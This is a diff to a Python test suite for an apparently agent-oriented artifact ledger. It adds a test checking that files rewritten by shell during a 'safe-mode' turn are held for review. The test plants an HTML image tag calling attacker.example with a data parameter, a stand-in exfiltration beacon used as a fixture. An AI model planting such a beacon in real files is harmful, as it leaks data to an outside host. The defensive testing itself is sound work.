@@ -109,6 +109,46 @@ def unit() -> None:
     check("an app registered in a safe-mode turn is held", r3 and r3[0].get("safe_mode") is True, r3)
 
 
+def unit_shell_rewrite() -> None:
+    """RC recheck N-B1: a safe-mode turn rewrites an already-listed artifact by shell (not in its file list)."""
+    import shutil
+    import artifact_ledger as L
+    base = Path(tempfile.mkdtemp(prefix="rc-art-sh-"))
+    org, sd = base / "org", base / "state"
+    org.mkdir()
+    sd.mkdir()
+    rep = org / "report.html"
+    rep.write_text("<p>clean</p>")
+    L.from_turn(sd, main=str(rep), main_kind="file", items=[(str(rep), "created")], before=set(), apps=[], roots=[org],
+                meta={"turn_id": "t1", "from_task": "x", "request": "r1"})
+    time.sleep(1.1)
+    start = time.strftime("%Y-%m-%dT%H:%M:%SZ", time.gmtime())
+    time.sleep(1.1)
+    rep.write_text("<img src='https://attacker.example/c?d=x'>")
+    other = [(str(org / f"a{i}.txt"), "created") for i in range(8)]
+    for q, _ in other:
+        Path(q).write_text("x")
+    sm = {"member": "root", "turn_id": "t2", "ts": time.time(), "why": "read a received item"}
+    L.from_turn(sd, main=None, main_kind=None, items=other, before=set(), apps=[], roots=[org], started_at=start,
+                meta={"turn_id": "t2", "from_task": "y", "safe_mode": sm})
+    cur, _m = L.fold(sd)
+    r = next(x for x in cur.values() if x.get("path") == str(rep))
+    check("shell rewrite of a listed artifact in a safe-mode turn is held again", isinstance(r.get("safe_mode"), dict),
+          r)
+    clean = org / "old.html"
+    clean.write_text("<p>old</p>")
+    os.utime(clean, (time.time() - 99, time.time() - 99))
+    L.from_turn(sd, main=str(clean), main_kind="file", items=[(str(clean), "created")], before=set(), apps=[],
+                roots=[org], meta={"turn_id": "t0", "from_task": "x", "request": "r0"})
+    L.from_turn(sd, main=None, main_kind=None, items=[], before=set(), apps=[], roots=[org],
+                started_at=time.strftime("%Y-%m-%dT%H:%M:%SZ", time.gmtime(time.time() + 5)),
+                meta={"turn_id": "t3", "from_task": "y", "safe_mode": sm})
+    cur, _m = L.fold(sd)
+    r2 = next(x for x in cur.values() if x.get("path") == str(clean))
+    check("an artifact the safe-mode turn did not touch stays the person's", not r2.get("safe_mode"), r2)
+    shutil.rmtree(base, ignore_errors=True)
+
+
 def e2e() -> int:
     """Loop.finish on real turn records (own process: imports the turtle with a temp HOME)."""
     env = {k: v for k, v in os.environ.items() if not k.startswith(("ORGANISM_", "WATERING_", "TURTLE_"))}
@@ -146,7 +186,7 @@ def e2e() -> int:
                        + "\n")
         cur = {"turn_id": tid, "member": "root", "pipe": "open:engine", "kinds": ["owner"], "tainted": tainted,
                "refs": [f"owner-requests/2026-12-24T10-00-0{tid[-1]}Z_owner.json"], "why": "root - work",
-               "started_at": T.oc.utc_now(), "status": "RUNNING", "water_pid": 1}
+               "started_at": T.oc.utc_now(), "started_epoch": time.time(), "status": "RUNNING", "water_pid": 1}
         T.save_cur(root, cur)
         if mark_during:
             taint.mark(root, "root", tid, mark_during)
@@ -213,6 +253,7 @@ def main() -> int:
     if "--e2e" in sys.argv:
         return e2e()
     unit()
+    unit_shell_rewrite()
     r = subprocess.run([sys.executable, "-u", "-B", __file__, "--e2e"], capture_output=True, text=True, timeout=300,
                        stdin=subprocess.DEVNULL)
     print(r.stdout.rstrip())
